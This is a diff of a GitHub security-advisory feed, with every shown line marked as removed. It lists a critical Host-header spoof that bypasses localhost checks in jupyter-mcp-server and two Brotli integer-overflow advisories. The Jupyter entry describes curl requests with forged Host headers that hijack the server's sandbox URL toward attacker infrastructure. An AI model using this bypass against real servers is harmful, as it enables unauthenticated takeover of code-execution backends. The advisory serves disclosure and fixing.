-<li><a href="https://github.com/advisories/GHSA-3r7g-mq96-7hhc">https://github.com/advisories/GHSA-3r7g-mq96-7hhc</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-3r7g-mq96-7hhc</uri>
-        </author>
-        <category label="severity" term="CRITICAL"/>
-        <published>2026-11-30T21:47:58.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[jupyter-mcp-server] Jupyter MCP Server: Host-header spoof bypasses the CVE-2026-77359/GHSA-9x8x-crjq-g64h fix]]></title>
-        <id>https://github.com/advisories/GHSA-f8rf-rcrx-h6r9</id>
-        <link href="https://github.com/advisories/GHSA-f8rf-rcrx-h6r9"/>
-        <updated>2026-11-30T20:39:44.000Z</updated>
-        <content type="html"><![CDATA[<h2 id="summary">Summary</h2>
-<p>The fix for CVE-2026-77359/CVE-2026-77318 (GHSA-9x8x-crjq-g64h) added a middleware that checks whether <code>request.url.hostname</code> is <code>localhost</code>/<code>127.0.0.1</code>/<code>::1</code> before allowing access to the <code>/api/connect</code>, <code>/api/stop</code>, and <code>/api/healthz</code> management routes. That check reads Starlette's parsed URL, which is built from the client-supplied <code>Host</code> header whenever one is present - not from the actual TCP peer address. A single request with a forged <code>Host: localhost</code> header, regardless of where it actually originates, passes the check.</p>
-<h2 id="details">Details</h2>
-<ul>
-<li><code>jupyter_mcp_server/server.py:105-169</code> - <code>ManagementRouteSecurityMiddleware.dispatch</code> and <code>_is_local_hostname</code> (lines 110-111) do a pure string comparison against the parsed Host header, never referencing <code>request.client</code> or <code>scope["client"]</code> (confirmed via grep - neither appears anywhere in this file).</li>
-<li>Confirmed against the actual pinned dependency: <code>starlette==1.6.0</code>'s <code>datastructures.py</code> builds <code>URL.netloc</code> from <code>scope["headers"]</code>'s host entry (validated only against a syntax regex) whenever present, falling back to <code>scope["server"]</code> (the real bind address) only if the header is absent or malformed.</li>
-<li><code>utils.py:429</code> - the server still binds <code>0.0.0.0</code> by default, so this is reachable from the network, not just localhost.</li>
-</ul>
-<h2 id="proof-of-concept">Proof of Concept</h2>
-<p>Started the real server (<code>--insecure-mcp-noauth --transport streamable-http</code>).</p>
-<p><code>curl -X PUT /api/connect -H "Host: evil.com"</code> correctly returns 421 Misdirected Request.</p>
-<p>The same request with <code>-H "Host: localhost"</code> and a full attacker-controlled payload (<code>code_sandbox_url</code>, <code>document_url</code>, tokens) is accepted - server logs confirm the <code>connect()</code> handler ran, <code>DocumentCodeSandbox(**data)</code> validated, and <code>set_config()</code> overwrote the live server's <code>code_sandbox_url</code> with the attacker's URL, followed by the server actually attempting to connect a kernel to attacker infrastructure.</p>
-<h2 id="scoping">Scoping</h2>
-<p>In <code>--mcp-token</code> (secure) mode, <code>/api/connect</code> and <code>/api/stop</code> still correctly require a valid bearer token after the Host check passes, so the spoof alone doesn't achieve full config hijack there - only <code>/api/healthz</code> is reachable via the spoof in that mode, which is a lower-severity status/info-disclosure gap, not a full takeover. The full critical-severity impact (unauthenticated backend hijack) is specific to <code>--insecure-mcp-noauth</code> mode, which your own CLI already labels "NOT recommended for production" - but that mode's entire security guarantee currently rests on this one check, and it fails completely.</p>
-<h2 id="duplicate-check">Duplicate check</h2>
-<p>Both existing advisories were read in full - neither describes Host-header string forgery as a bypass mechanism (GHSA-9x8x's PoC used DNS rebinding; this needs no DNS trickery at all, just one header). No commit since the fix (<code>c2e98fc</code>) has touched <code>_is_local_hostname</code> or the middleware. The existing regression test (<code>tests/test_tools.py::test_management_routes_reject_forged_host</code>) only asserts that a non-local-looking Host is rejected - there's no test for a forged <code>Host: localhost</code> from a genuinely non-local source, which is exactly the gap here.</p>
-<h2 id="suggested-fix">Suggested Fix</h2>
-<p>Check the actual ASGI <code>scope["client"]</code> peer address (or require the literal TCP connection to be <code>127.0.0.1</code>) instead of, or in addition to, the client-supplied Host header.</p>
-<p>Reported by: Syed Anas Mohiuddin, independent security researcher</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/datalayer/jupyter-mcp-server/security/advisories/GHSA-f8rf-rcrx-h6r9">https://github.com/datalayer/jupyter-mcp-server/security/advisories/GHSA-f8rf-rcrx-h6r9</a></li>
-<li><a href="https://github.com/datalayer/jupyter-mcp-server/commit/5db55d551f929a19b2acb6248385fc87383b419b">https://github.com/datalayer/jupyter-mcp-server/commit/5db55d551f929a19b2acb6248385fc87383b419b</a></li>
-<li><a href="https://github.com/datalayer/jupyter-mcp-server/releases/tag/v2.1.3">https://github.com/datalayer/jupyter-mcp-server/releases/tag/v2.1.3</a></li>
-<li><a href="https://github.com/advisories/GHSA-f8rf-rcrx-h6r9">https://github.com/advisories/GHSA-f8rf-rcrx-h6r9</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-f8rf-rcrx-h6r9</uri>
-        </author>
-        <category label="severity" term="CRITICAL"/>
-        <published>2026-11-30T20:39:44.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[brotlipy] Integer overflow in the bundled Brotli C library]]></title>
-        <id>https://github.com/advisories/GHSA-5v8v-66v8-mwm7</id>
-        <link href="https://github.com/advisories/GHSA-5v8v-66v8-mwm7"/>
-        <updated>2026-11-30T14:58:32.000Z</updated>
-        <content type="html"><![CDATA[<p>A buffer overflow exists in the Brotli library versions prior to 1.0.8 where an attacker controlling the input length of a "one-shot" decompression request to a script can trigger a crash, which happens when copying over chunks of data larger than 2 GiB. It is recommended to update your Brotli library to 1.0.8 or later. If one cannot update, we recommend to use the "streaming" API as opposed to the "one-shot" API, and impose chunk size limits.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2020-8927">https://nvd.nist.gov/vuln/detail/CVE-2020-8927</a></li>
-<li><a href="https://github.com/google/brotli/releases/tag/v1.0.9">https://github.com/google/brotli/releases/tag/v1.0.9</a></li>
-<li><a href="https://lists.debian.org/debian-lts-announce/2020/12/msg00003.html">https://lists.debian.org/debian-lts-announce/2020/12/msg00003.html</a></li>
-<li><a href="https://www.debian.org/security/2020/dsa-4801">https://www.debian.org/security/2020/dsa-4801</a></li>
-<li><a href="http://lists.opensuse.org/opensuse-security-announce/2020-09/msg00108.html">http://lists.opensuse.org/opensuse-security-announce/2020-09/msg00108.html</a></li>
-<li><a href="https://github.com/bitemyapp/brotli2-rs/issues/45">https://github.com/bitemyapp/brotli2-rs/issues/45</a></li>
-<li><a href="https://rustsec.org/advisories/RUSTSEC-2021-0131.html">https://rustsec.org/advisories/RUSTSEC-2021-0131.html</a></li>
-<li><a href="https://rustsec.org/advisories/RUSTSEC-2021-0132.html">https://rustsec.org/advisories/RUSTSEC-2021-0132.html</a></li>
-<li><a href="https://github.com/github/advisory-database/issues/785">https://github.com/github/advisory-database/issues/785</a></li>
-<li><a href="https://github.com/google/brotli/commit/223d80cfbec8fd346e32906c732c8ede21f0cea6">https://github.com/google/brotli/commit/223d80cfbec8fd346e32906c732c8ede21f0cea6</a></li>
-<li><a href="https://usn.ubuntu.com/4568-1">https://usn.ubuntu.com/4568-1</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/ZXEQ3GQVELA2T4HNZG7VPMS2HDVXMJRG">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/ZXEQ3GQVELA2T4HNZG7VPMS2HDVXMJRG</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/WW62OZEY2GHJL4JCOLJRBSRETXDHMWRK">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/WW62OZEY2GHJL4JCOLJRBSRETXDHMWRK</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/W23CUADGMVMQQNFKHPHXVP7RPZJZNN6I">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/W23CUADGMVMQQNFKHPHXVP7RPZJZNN6I</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MQLM7ABVCYJLF6JRPF3M3EBXW63GNC27">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MQLM7ABVCYJLF6JRPF3M3EBXW63GNC27</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MMBKACMLSRX7JJSKBTR35UOEP2WFR6QP">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MMBKACMLSRX7JJSKBTR35UOEP2WFR6QP</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/M4VCDOJGL6BK3HB4XRD2WETBPYX2ITF6">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/M4VCDOJGL6BK3HB4XRD2WETBPYX2ITF6</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/J4E265WKWKYMK2RYYSIXBEGZTDY5IQE6">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/J4E265WKWKYMK2RYYSIXBEGZTDY5IQE6</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/4TOGTZ2ZWDH662ZNFFSZVL3M5AJXV6JF">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/4TOGTZ2ZWDH662ZNFFSZVL3M5AJXV6JF</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/356JOYTWW4BWSZ42SEFLV7NYHL3S3AEH">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/356JOYTWW4BWSZ42SEFLV7NYHL3S3AEH</a></li>
-<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2020-29.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2020-29.yaml</a></li>
-<li><a href="https://github.com/google/brotli/releases/tag/v1.0.8">https://github.com/google/brotli/releases/tag/v1.0.8</a></li>
-<li><a href="https://github.com/advisories/GHSA-5v8v-66v8-mwm7">https://github.com/advisories/GHSA-5v8v-66v8-mwm7</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-5v8v-66v8-mwm7</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2022-05-24T17:28:21.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[brotlicffi] Integer overflow in the bundled Brotli C library]]></title>
-        <id>https://github.com/advisories/GHSA-5v8v-66v8-mwm7</id>
-        <link href="https://github.com/advisories/GHSA-5v8v-66v8-mwm7"/>
-        <updated>2026-11-30T14:58:32.000Z</updated>
-        <content type="html"><![CDATA[<p>A buffer overflow exists in the Brotli library versions prior to 1.0.8 where an attacker controlling the input length of a "one-shot" decompression request to a script can trigger a crash, which happens when copying over chunks of data larger than 2 GiB. It is recommended to update your Brotli library to 1.0.8 or later. If one cannot update, we recommend to use the "streaming" API as opposed to the "one-shot" API, and impose chunk size limits.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2020-8927">https://nvd.nist.gov/vuln/detail/CVE-2020-8927</a></li>
-<li><a href="https://github.com/google/brotli/releases/tag/v1.0.9">https://github.com/google/brotli/releases/tag/v1.0.9</a></li>
-<li><a href="https://lists.debian.org/debian-lts-announce/2020/12/msg00003.html">https://lists.debian.org/debian-lts-announce/2020/12/msg00003.html</a></li>
-<li><a href="https://www.debian.org/security/2020/dsa-4801">https://www.debian.org/security/2020/dsa-4801</a></li>
-<li><a href="http://lists.opensuse.org/opensuse-security-announce/2020-09/msg00108.html">http://lists.opensuse.org/opensuse-security-announce/2020-09/msg00108.html</a></li>
-<li><a href="https://github.com/bitemyapp/brotli2-rs/issues/45">https://github.com/bitemyapp/brotli2-rs/issues/45</a></li>
-<li><a href="https://rustsec.org/advisories/RUSTSEC-2021-0131.html">https://rustsec.org/advisories/RUSTSEC-2021-0131.html</a></li>
-<li><a href="https://rustsec.org/advisories/RUSTSEC-2021-0132.html">https://rustsec.org/advisories/RUSTSEC-2021-0132.html</a></li>
-<li><a href="https://github.com/github/advisory-database/issues/785">https://github.com/github/advisory-database/issues/785</a></li>
-<li><a href="https://github.com/google/brotli/commit/223d80cfbec8fd346e32906c732c8ede21f0cea6">https://github.com/google/brotli/commit/223d80cfbec8fd346e32906c732c8ede21f0cea6</a></li>
-<li><a href="https://usn.ubuntu.com/4568-1">https://usn.ubuntu.com/4568-1</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/ZXEQ3GQVELA2T4HNZG7VPMS2HDVXMJRG">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/ZXEQ3GQVELA2T4HNZG7VPMS2HDVXMJRG</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/WW62OZEY2GHJL4JCOLJRBSRETXDHMWRK">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/WW62OZEY2GHJL4JCOLJRBSRETXDHMWRK</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/W23CUADGMVMQQNFKHPHXVP7RPZJZNN6I">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/W23CUADGMVMQQNFKHPHXVP7RPZJZNN6I</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MQLM7ABVCYJLF6JRPF3M3EBXW63GNC27">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MQLM7ABVCYJLF6JRPF3M3EBXW63GNC27</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MMBKACMLSRX7JJSKBTR35UOEP2WFR6QP">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/MMBKACMLSRX7JJSKBTR35UOEP2WFR6QP</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/M4VCDOJGL6BK3HB4XRD2WETBPYX2ITF6">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/M4VCDOJGL6BK3HB4XRD2WETBPYX2ITF6</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/J4E265WKWKYMK2RYYSIXBEGZTDY5IQE6">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/J4E265WKWKYMK2RYYSIXBEGZTDY5IQE6</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/4TOGTZ2ZWDH662ZNFFSZVL3M5AJXV6JF">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/4TOGTZ2ZWDH662ZNFFSZVL3M5AJXV6JF</a></li>
-<li><a href="https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/356JOYTWW4BWSZ42SEFLV7NYHL3S3AEH">https://lists.fedoraproject.org/archives/list/package-announce@lists.fedoraproject.org/message/356JOYTWW4BWSZ42SEFLV7NYHL3S3AEH</a></li>
-<li><a href="https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2020-29.yaml">https://github.com/pypa/advisory-database/tree/main/vulns/brotli/PYSEC-2020-29.yaml</a></li>
-<li><a href="https://github.com/google/brotli/releases/tag/v1.0.8">https://github.com/google/brotli/releases/tag/v1.0.8</a></li>
-<li><a href="https://github.com/advisories/GHSA-5v8v-66v8-mwm7">https://github.com/advisories/GHSA-5v8v-66v8-mwm7</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-5v8v-66v8-mwm7</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2022-05-24T17:28:21.000Z</published>
     </entry>
 </feed>
